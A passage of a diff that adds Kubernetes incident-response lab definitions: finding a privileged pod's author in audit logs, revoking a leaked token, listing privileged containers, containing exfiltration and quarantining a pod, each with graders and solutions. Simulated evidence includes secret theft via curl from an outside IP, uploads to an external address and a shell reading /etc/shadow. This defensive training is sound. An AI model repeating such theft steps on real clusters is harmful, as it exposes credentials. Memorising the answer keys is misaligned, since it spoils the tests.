kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"team-b\",\"apiVersion\":\"v1\",\"name\":\"api\"},\"responseStatus\":{\"metadata\":{},\"code\":201},\"requestReceivedTimestamp\":\"2026-01-14T08:20:44.120000Z\",\"stageTimestamp\":\"2026-01-14T08:20:44.141000Z\",\"requestObject\":{\"kind\":\"Pod\",\"apiVersion\":\"v1\",\"metadata\":{\"name\":\"api\",\"namespace\":\"team-b\"},\"spec\":{\"containers\":[{\"name\":\"app\",\"image\":\"nginx:1.27\"}]}}}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Request\",\"auditID\":\"9e7a0003-3c1b-4d2e-8f90-1a2b3c4d0003\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/team-b/pods\",\"verb\":\"create\",\"user\":{\"username\":\"tom\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.35\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"team-b\",\"apiVersion\":\"v1\",\"name\":\"debug-tools\"},\"responseStatus\":{\"metadata\":{},\"code\":201},\"requestReceivedTimestamp\":\"2026-01-14T09:12:03.120000Z\",\"stageTimestamp\":\"2026-01-14T09:12:03.141000Z\",\"requestObject\":{\"kind\":\"Pod\",\"apiVersion\":\"v1\",\"metadata\":{\"name\":\"debug-tools\",\"namespace\":\"team-b\"},\"spec\":{\"hostPID\":true,\"containers\":[{\"name\":\"tools\",\"image\":\"busybox:1.36\",\"command\":[\"sleep\",\"infinity\"],\"securityContext\":{\"privileged\":true}}]}}}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Request\",\"auditID\":\"9e7a0004-3c1b-4d2e-8f90-1a2b3c4d0004\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/team-b/pods\",\"verb\":\"create\",\"user\":{\"username\":\"ana\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.21\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"team-b\",\"apiVersion\":\"v1\",\"name\":\"probe\"},\"responseStatus\":{\"metadata\":{},\"code\":403},\"requestReceivedTimestamp\":\"2026-01-14T09:40:19.120000Z\",\"stageTimestamp\":\"2026-01-14T09:40:19.141000Z\",\"requestObject\":{\"kind\":\"Pod\",\"apiVersion\":\"v1\",\"metadata\":{\"name\":\"probe\",\"namespace\":\"team-b\"},\"spec\":{\"hostPID\":true,\"containers\":[{\"name\":\"tools\",\"image\":\"busybox:1.36\",\"command\":[\"sleep\",\"infinity\"],\"securityContext\":{\"privileged\":true}}]}}}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Request\",\"auditID\":\"9e7a0005-3c1b-4d2e-8f90-1a2b3c4d0005\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/team-a/pods\",\"verb\":\"create\",\"user\":{\"username\":\"system:serviceaccount:kube-system:replicaset-controller\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"172.30.1.2\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"team-a\",\"apiVersion\":\"v1\",\"name\":\"web-7c5d9-x2k4p\"},\"responseStatus\":{\"metadata\":{},\"code\":201},\"requestReceivedTimestamp\":\"2026-01-14T10:02:51.120000Z\",\"stageTimestamp\":\"2026-01-14T10:02:51.141000Z\",\"requestObject\":{\"kind\":\"Pod\",\"apiVersion\":\"v1\",\"metadata\":{\"name\":\"web-7c5d9-x2k4p\",\"namespace\":\"team-a\"},\"spec\":{\"containers\":[{\"name\":\"app\",\"image\":\"nginx:1.27\"}]}}}\n",
+          "mode": "600"
+        },
+        {
+          "path": "/root/incident/",
+          "content": ""
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The author and pod are identified",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/incident/user.txt",
+            "matches": "^\\s*tom\\s*$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "cat /root/incident/pod.txt",
+            "matches": "^\\s*debug-tools\\s*$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The pod is gone and baseline is enforced",
+        "checks": [
+          {
+            "type": "resourceExists",
+            "kind": "Pod",
+            "name": "debug-tools",
+            "namespace": "team-b",
+            "negate": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "Namespace",
+            "name": "team-b",
+            "query": "metadata.labels['pod-security.kubernetes.io/enforce']",
+            "equals": "baseline"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl run t -n team-b --image=busybox:1.36 --overrides='{\"spec\":{\"containers\":[{\"name\":\"t\",\"image\":\"busybox:1.36\",\"securityContext\":{\"privileged\":true}}]}}'",
+            "contains": "violates PodSecurity"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "api",
+            "query": "status.phase",
+            "namespace": "team-b",
+            "equals": "Running"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`jq -c 'select(.verb == \"create\" and .objectRef.resource == \"pods\") | [.user.username, .objectRef.name, .responseStatus.code, (.requestObject.spec.containers[].securityContext.privileged // false)]' audit.log`",
+        "cost": 10
+      },
+      {
+        "text": "Response code `403` means the request was rejected; you want the one that succeeded (`201`).",
+        "cost": 5
+      },
+      {
+        "text": "`kubectl label ns team-b pod-security.kubernetes.io/enforce=baseline`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "jq -c 'select(.verb == \"create\" and .objectRef.resource == \"pods\") | [.user.username, .objectRef.name, .responseStatus.code, (.requestObject.spec.containers[].securityContext.privileged // false)]' /var/log/kubernetes/audit/audit.log",
+      "echo tom > /root/incident/user.txt",
+      "echo debug-tools > /root/incident/pod.txt",
+      "kubectl delete pod debug-tools -n team-b",
+      "kubectl label ns team-b pod-security.kubernetes.io/enforce=baseline"
+    ],
+    "explanation": "`Metadata` level tells you who did what to which object; `Request` level adds the body, which is what you need to know *how* a pod was configured at creation. Log pod and workload writes at `Request` (not `RequestResponse`, which doubles the volume) and keep Secrets at `Metadata`.\n\nNote the failed attempt by `ana`: a `403` is evidence too. Someone probing for privileged access is worth a conversation even when the control held.",
+    "references": [
+      "https://kubernetes.io/docs/tasks/debug/debug-cluster/audit/",
+      "https://kubernetes.io/docs/concepts/security/pod-security-admission/"
+    ]
+  },
+  {
+    "id": "lab-187",
+    "number": 187,
+    "title": "Trace and Revoke a Leaked ServiceAccount Token",
+    "domain": 6,
+    "difficulty": "hard",
+    "xp": 350,
+    "timeLimitMinutes": 25,
+    "tags": [
+      "audit-analysis",
+      "forensics",
+      "serviceaccounts",
+      "incident-response"
+    ],
+    "summary": "Spot a token used from outside the cluster in the audit log, find what kind of token it was, and revoke it.",
+    "scenario": "The ServiceAccount `ci/deployer` is used by the CI runner pod to roll out `shop/web`. The audit log (`/var/log/kubernetes/audit/audit.log`) shows it reading Secrets at night.\n\n1. Write the source IP address of the requests that did **not** come from the runner pod to `/root/incident/ip.txt`.\n2. Those requests carry no pod binding in `user.extra`, so they used a long-lived token stored in a Secret, not a bound token. Revoke it by deleting that Secret. Keep the ServiceAccount.\n3. Stop the ServiceAccount from getting new long-lived tokens mounted: set `automountServiceAccountToken: false` on it (the runner uses a projected token).",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: ci\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: ServiceAccount\nmetadata:\n  name: deployer\n  namespace: ci\n",
+        "apiVersion: v1\nkind: Secret\nmetadata:\n  name: deployer-token\n  namespace: ci\n  annotations:\n    kubernetes.io/service-account.name: deployer\ntype: kubernetes.io/service-account-token\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: Role\nmetadata:\n  name: deployer\n  namespace: shop\nrules:\n- apiGroups: [\"apps\"]\n  resources: [\"deployments\"]\n  verbs: [\"get\", \"patch\"]\n- apiGroups: [\"\"]\n  resources: [\"secrets\"]\n  verbs: [\"get\", \"list\"]\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: RoleBinding\nmetadata:\n  name: deployer\n  namespace: shop\nroleRef:\n  apiGroup: rbac.authorization.k8s.io\n  kind: Role\n  name: deployer\nsubjects:\n- kind: ServiceAccount\n  name: deployer\n  namespace: ci\n"
+      ],
+      "files": [
+        {
+          "path": "/var/log/kubernetes/audit/audit.log",
+          "content": "{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0001-3c1b-4d2e-8f90-1a2b3c4d0001\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/deployments/web\",\"verb\":\"patch\",\"user\":{\"username\":\"system:serviceaccount:ci:deployer\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:ci\",\"system:authenticated\"],\"extra\":{\"authentication.kubernetes.io/pod-name\":[\"runner-5d8f7c9b6-lq2wz\"],\"authentication.kubernetes.io/pod-uid\":[\"8c1d2e3f-4a5b-4c6d-9e7f-0a1b2c3d4e5f\"],\"authentication.kubernetes.io/credential-id\":[\"JTI=6f1c9d0e-2b7a-4f3e-8d5c-1a9b8c7d6e5f\"]}},\"sourceIPs\":[\"10.244.0.41\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"deployments\",\"namespace\":\"shop\",\"apiVersion\":\"v1\",\"name\":\"web\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T06:00:12.120000Z\",\"stageTimestamp\":\"2026-01-14T06:00:12.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0002-3c1b-4d2e-8f90-1a2b3c4d0002\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/deployments/web\",\"verb\":\"get\",\"user\":{\"username\":\"system:serviceaccount:ci:deployer\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:ci\",\"system:authenticated\"],\"extra\":{\"authentication.kubernetes.io/pod-name\":[\"runner-5d8f7c9b6-lq2wz\"],\"authentication.kubernetes.io/pod-uid\":[\"8c1d2e3f-4a5b-4c6d-9e7f-0a1b2c3d4e5f\"],\"authentication.kubernetes.io/credential-id\":[\"JTI=6f1c9d0e-2b7a-4f3e-8d5c-1a9b8c7d6e5f\"]}},\"sourceIPs\":[\"10.244.0.41\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"deployments\",\"namespace\":\"shop\",\"apiVersion\":\"v1\",\"name\":\"web\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T06:00:13.120000Z\",\"stageTimestamp\":\"2026-01-14T06:00:13.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0003-3c1b-4d2e-8f90-1a2b3c4d0003\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:ci:deployer\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:ci\",\"system:authenticated\"]},\"sourceIPs\":[\"198.51.100.23\"],\"userAgent\":\"curl/8.5.0\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"shop\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T02:14:40.120000Z\",\"stageTimestamp\":\"2026-01-14T02:14:40.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0004-3c1b-4d2e-8f90-1a2b3c4d0004\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/secrets/stripe-api\",\"verb\":\"get\",\"user\":{\"username\":\"system:serviceaccount:ci:deployer\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:ci\",\"system:authenticated\"]},\"sourceIPs\":[\"198.51.100.23\"],\"userAgent\":\"curl/8.5.0\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"shop\",\"apiVersion\":\"v1\",\"name\":\"stripe-api\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T02:14:52.120000Z\",\"stageTimestamp\":\"2026-01-14T02:14:52.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0005-3c1b-4d2e-8f90-1a2b3c4d0005\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/kube-system/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:ci:deployer\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:ci\",\"system:authenticated\"]},\"sourceIPs\":[\"198.51.100.23\"],\"userAgent\":\"curl/8.5.0\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"kube-system\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":403},\"requestReceivedTimestamp\":\"2026-01-14T02:15:07.120000Z\",\"stageTimestamp\":\"2026-01-14T02:15:07.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0006-3c1b-4d2e-8f90-1a2b3c4d0006\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/pods\",\"verb\":\"get\",\"user\":{\"username\":\"kubernetes-admin\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"172.30.1.2\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"shop\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T07:30:00.120000Z\",\"stageTimestamp\":\"2026-01-14T07:30:00.141000Z\"}\n",
+          "mode": "600"
+        },
+        {
+          "path": "/root/incident/",
+          "content": ""
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The external source is identified",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/incident/ip.txt",
+            "matches": "^\\s*198\\.51\\.100\\.23\\s*$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The long-lived token is revoked",
+        "checks": [
+          {
+            "type": "resourceExists",
+            "kind": "Secret",
+            "name": "deployer-token",
+            "namespace": "ci",
+            "negate": true
+          },
+          {
+            "type": "resourceExists",
+            "kind": "ServiceAccount",
+            "name": "deployer",
+            "namespace": "ci"
+          },
+          {
+            "type": "resourceField",
+            "kind": "ServiceAccount",
+            "name": "deployer",
+            "query": "automountServiceAccountToken",
+            "namespace": "ci",
+            "equals": false
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`jq -r 'select(.user.username == \"system:serviceaccount:ci:deployer\") | [.sourceIPs[0], .userAgent, (.user.extra[\"authentication.kubernetes.io/pod-name\"][0] // \"-\")] | @tsv' audit.log | sort -u`",
+        "cost": 10
+      },
+      {
+        "text": "Long-lived tokens are Secrets of type `kubernetes.io/service-account-token`: `kubectl get secrets -n ci --field-selector type=kubernetes.io/service-account-token`.",
+        "cost": 5
+      },
+      {
+        "text": "Deleting the Secret invalidates its token immediately. `kubectl patch sa deployer -n ci -p '{\"automountServiceAccountToken\": false}'`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "jq -r 'select(.user.username == \"system:serviceaccount:ci:deployer\") | [.sourceIPs[0], .userAgent, (.user.extra[\"authentication.kubernetes.io/pod-name\"][0] // \"-\")] | @tsv' /var/log/kubernetes/audit/audit.log | sort -u",
+      "echo 198.51.100.23 > /root/incident/ip.txt",
+      "kubectl get secrets -n ci",
+      "kubectl delete secret deployer-token -n ci",
+      "kubectl patch sa deployer -n ci -p '{\"automountServiceAccountToken\": false}'"
+    ],
+    "explanation": "Bound ServiceAccount tokens (the default since 1.22) expire, are tied to a pod, and the API server records that pod and a credential ID in `user.extra`. Legacy tokens stored in `kubernetes.io/service-account-token` Secrets never expire and carry no binding: once copied out of the cluster, they work from anywhere until the Secret is deleted.\n\nSo an audit entry for a ServiceAccount from an unknown IP *without* pod info points straight at a leaked legacy token. Since 1.30, Kubernetes labels unused legacy tokens as invalid and cleans them up; find and remove the rest proactively.",
+    "references": [
+      "https://kubernetes.io/docs/reference/access-authn-authz/service-accounts-admin/#legacy-serviceaccount-token-cleaner",
+      "https://kubernetes.io/docs/concepts/security/service-accounts/#authenticating-credentials"
+    ]
+  },
+  {
+    "id": "lab-188",
+    "number": 188,
+    "title": "Audit Privileged Containers from the Node",
+    "domain": 6,
+    "difficulty": "easy",
+    "xp": 100,
+    "timeLimitMinutes": 15,
+    "tags": [
+      "forensics",
+      "crictl",
+      "runtime-security"
+    ],
+    "summary": "Ask the container runtime, not the API, which containers run privileged on this node.",
+    "scenario": "The API server may not tell the whole story, so inspect the node's container runtime directly.\n\nUsing `crictl`, find every **privileged** container on this node outside `kube-system`. Write each as `namespace/pod`, one per line, sorted, to `/root/privileged.txt`.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: ops\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: monitoring\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: node-debug\n  namespace: ops\n  labels:\n    app: node-debug\nspec:\n  containers:\n  - name: app\n    image: busybox:1.36\n    command: [\"sleep\", \"infinity\"]\n    securityContext:\n      privileged: true\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: backup\n  namespace: ops\n  labels:\n    app: backup\nspec:\n  containers:\n  - name: app\n    image: busybox:1.36\n    command: [\"sleep\", \"infinity\"]\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: web\n  namespace: shop\n  labels:\n    app: web\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: cart\n  namespace: shop\n  labels:\n    app: cart\nspec:\n  containers:\n  - name: app\n    image: redis:7.4-alpine\n    securityContext:\n      capabilities:\n        add: [\"NET_ADMIN\"]\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: node-agent\n  namespace: monitoring\n  labels:\n    app: node-agent\nspec:\n  containers:\n  - name: app\n    image: busybox:1.36\n    command: [\"sleep\", \"infinity\"]\n    securityContext:\n      privileged: true\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The privileged containers are listed",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/privileged.txt",
+            "matches": "^monitoring/node-agent\\nops/node-debug\\n?$"
+          },
+          {
+            "type": "historyMatches",
+            "pattern": "crictl"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`crictl inspect <id>` reports `.info.privileged` and the pod labels under `.status.labels`.",
+        "cost": 10
+      },
+      {
+        "text": "Loop: `for c in $(crictl ps -q); do crictl inspect $c | jq -r 'select(.info.privileged) | .status.labels[\"io.kubernetes.pod.namespace\"] + \"/\" + .status.labels[\"io.kubernetes.pod.name\"]'; done`.",
+        "cost": 5
+      },
+      {
+        "text": "`NET_ADMIN` is a dangerous capability but not privileged mode.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "for c in $(crictl ps -q); do crictl inspect $c | jq -r 'select(.info.privileged) | .status.labels[\"io.kubernetes.pod.namespace\"] + \"/\" + .status.labels[\"io.kubernetes.pod.name\"]'; done | grep -v '^kube-system/' | sort > /root/privileged.txt",
+      "cat /root/privileged.txt"
+    ],
+    "explanation": "`crictl` talks to the CRI runtime (containerd) on the node and shows what is actually running, including containers whose pods were created with a stolen kubeconfig or as static pods dropped into `/etc/kubernetes/manifests`, which never pass admission.\n\nPrivileged mode disables almost every isolation mechanism: all capabilities, all devices, no seccomp or AppArmor confinement. Treat each privileged container outside the system namespaces as a finding that needs an owner and a justification.",
+    "references": [
+      "https://kubernetes.io/docs/tasks/debug/debug-cluster/crictl/",
+      "https://kubernetes.io/docs/concepts/security/linux-kernel-security-constraints/"
+    ]
+  },
+  {
+    "id": "lab-189",
+    "number": 189,
+    "title": "Stop Data Exfiltration Found in Container Logs",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "forensics",
+      "crictl",
+      "networkpolicy",
+      "incident-response"
+    ],
+    "summary": "Read a container's logs through the runtime, spot exfiltration and lock down the pod's egress.",
+    "scenario": "Pod `invoice` in namespace `billing` loaded an untrusted plugin. Its logs are still on the node.\n\n1. Read the container's logs with `crictl` and write the IP address it uploaded data to into `/root/exfil-ip.txt`.\n2. Create NetworkPolicy `invoice-egress` in `billing` so pods labelled `app=invoice` can only send traffic to pods labelled `app=postgres` on TCP `5432`, plus DNS (`53` UDP and TCP) to `kube-dns`. Do not delete the pod: it is evidence.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: billing\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: invoice\n  namespace: billing\n  labels:\n    app: invoice\n  annotations:\n    cks.lab/logs: \"2026-01-15T08:59:58Z INFO  invoice worker started, db=postgres.billing.svc:5432\\n2026-01-15T09:00:01Z INFO  connected to postgres\\n2026-01-15T09:14:22Z DEBUG plugin 'pdf-export' v0.4.1 loaded from /tmp/plugins\\n2026-01-15T09:14:23Z DEBUG POST http://203.0.113.200:8443/upload size=48211 status=200\\n2026-01-15T09:14:31Z DEBUG POST http://203.0.113.200:8443/upload size=50192 status=200\\n2026-01-15T09:15:02Z INFO  invoice batch 4411 rendered\\n\"\nspec:\n  containers:\n  - name: invoice\n    image: nginx:1.27\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: postgres\n  namespace: billing\n  labels:\n    app: postgres\nspec:\n  containers:\n  - name: postgres\n    image: nginx:1.27\n    ports:\n    - containerPort: 5432\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: web\n  namespace: shop\n  labels:\n    app: web\nspec:\n  containers:\n  - name: web\n    image: nginx:1.27\n    ports:\n    - containerPort: 80\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The destination is identified",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/exfil-ip.txt",
+            "matches": "^\\s*203\\.0\\.113\\.200\\s*$"
+          },
+          {
+            "type": "historyMatches",
+            "pattern": "crictl logs"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Egress is restricted to the database",
+        "checks": [
+          {
+            "type": "resourceExists",
+            "kind": "NetworkPolicy",
+            "name": "invoice-egress",
+            "namespace": "billing"
+          },
+          {
+            "type": "resourceField",
+            "kind": "NetworkPolicy",
+            "name": "invoice-egress",
+            "query": "spec.policyTypes[*]",
+            "namespace": "billing",
+            "contains": "Egress"
+          },
+          {
+            "type": "connectivity",
+            "from": {
+              "namespace": "billing",
+              "pod": "invoice"
+            },
+            "to": "billing/postgres",
+            "port": 5432,
+            "expect": "allow"
+          },
+          {
+            "type": "connectivity",
+            "from": {
+              "namespace": "billing",
+              "pod": "invoice"
+            },
+            "to": "shop/web",
+            "port": 80,
+            "expect": "deny"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "invoice",
+            "query": "status.phase",
+            "namespace": "billing",
+            "equals": "Running"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`crictl ps --name invoice -q` gives the container ID; `crictl logs <id>`.",
+        "cost": 5
+      },
+      {
+        "text": "An egress policy needs `policyTypes: [Egress]`. Allow `app=postgres` on 5432, and DNS with `namespaceSelector: {}` plus `podSelector: {matchLabels: {k8s-app: kube-dns}}`.",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "crictl logs $(crictl ps --name invoice -q)",
+      "echo 203.0.113.200 > /root/exfil-ip.txt",
+      "cat <<'EOF' > /root/invoice-egress.yaml\napiVersion: networking.k8s.io/v1\nkind: NetworkPolicy\nmetadata:\n  name: invoice-egress\n  namespace: billing\nspec:\n  podSelector:\n    matchLabels:\n      app: invoice\n  policyTypes: [\"Egress\"]\n  egress:\n  - to:\n    - podSelector:\n        matchLabels:\n          app: postgres\n    ports:\n    - protocol: TCP\n      port: 5432\n  - to:\n    - namespaceSelector: {}\n      podSelector:\n        matchLabels:\n          k8s-app: kube-dns\n    ports:\n    - protocol: UDP\n      port: 53\n    - protocol: TCP\n      port: 53\nEOF",
+      "kubectl apply -f /root/invoice-egress.yaml"
+    ],
+    "explanation": "Containment beats deletion during an incident: a deleted pod takes its memory, its writable layer and often its logs with it. An egress NetworkPolicy cuts the attacker's channel while you collect evidence (`crictl logs`, `crictl inspect`, a checkpoint or a copy of the filesystem).\n\nDefault-deny egress with explicit allows is the long-term fix: an application that only talks to its database cannot upload anything anywhere, whatever plugin it loads.",
+    "references": [
+      "https://kubernetes.io/docs/concepts/services-networking/network-policies/",
+      "https://kubernetes.io/docs/tasks/debug/debug-cluster/crictl/"
+    ]
+  },
+  {
+    "id": "lab-190",
+    "number": 190,
+    "title": "Quarantine a Compromised Pod",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "falco",
+      "incident-response",
+      "networkpolicy",
+      "forensics"
+    ],
+    "summary": "Isolate the pod Falco flagged without destroying evidence: no traffic in or out, and out of its Service.",
+    "scenario": "Falco reported an interactive shell followed by a read of `/etc/shadow` in one of the `cart` pods in namespace `shop`. Forensics wants the pod **kept running** but fully isolated.\n\n1. Find the pod in Falco's output.\n2. Remove it from the `cart` Service by removing its `app` label, and label it `quarantine=true`.\n3. Create NetworkPolicy `quarantine` in `shop` that denies **all ingress and egress** for pods labelled `quarantine=true`.\n\nThe other `cart` pod must keep serving through the Service.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: cart-5f7d9\n  namespace: shop\n  labels:\n    app: cart\nspec:\n  containers:\n  - name: cart\n    image: nginx:1.27\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: cart-8k2mx\n  namespace: shop\n  labels:\n    app: cart\nspec:\n  containers:\n  - name: cart\n    image: nginx:1.27\n",
+        "apiVersion: v1\nkind: Service\nmetadata:\n  name: cart\n  namespace: shop\nspec:\n  clusterIP: 10.96.50.20\n  selector:\n    app: cart\n  ports:\n  - port: 80\n    targetPort: 80\n    protocol: TCP\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: client\n  namespace: shop\n  labels:\n    app: client\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n"
+      ],
+      "falcoEvents": [
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "72a304a0906c",
+          "container.name": "app",
+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "cart-5f7d9",
+          "evt.time": "09:02:41.118204771",
+          "evt.datetime": "2026-01-15T09:02:41.118204771Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "bash",
+          "proc.exepath": "/bin/bash",
+          "proc.cmdline": "bash",
+          "proc.pname": "runc",
+          "proc.tty": 34816
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "72a304a0906c",
+          "container.name": "app",
+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "cart-5f7d9",
+          "evt.time": "09:02:55.774019231",
+          "evt.datetime": "2026-01-15T09:02:55.774019231Z",
+          "evt.type": "openat",
+          "evt.dir": "<",
+          "evt.is_open_read": true,
+          "evt.is_open_write": false,
+          "fd.typechar": "f",
+          "fd.num": 3,
+          "fd.name": "/etc/shadow",
+          "proc.name": "cat",
+          "proc.exepath": "/usr/bin/cat",
+          "proc.cmdline": "cat /etc/shadow",
+          "proc.pname": "runc",
+          "proc.tty": 34816
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The pod is relabelled and still running",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "cart-5f7d9",
+            "query": "metadata.labels.quarantine",
+            "namespace": "shop",
+            "equals": "true"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "cart-5f7d9",
+            "query": "metadata.labels.app",
+            "namespace": "shop",
+            "absent": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "cart-5f7d9",
+            "query": "status.phase",
+            "namespace": "shop",
+            "equals": "Running"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "All traffic to and from it is blocked",
+        "checks": [
+          {
+            "type": "resourceField",
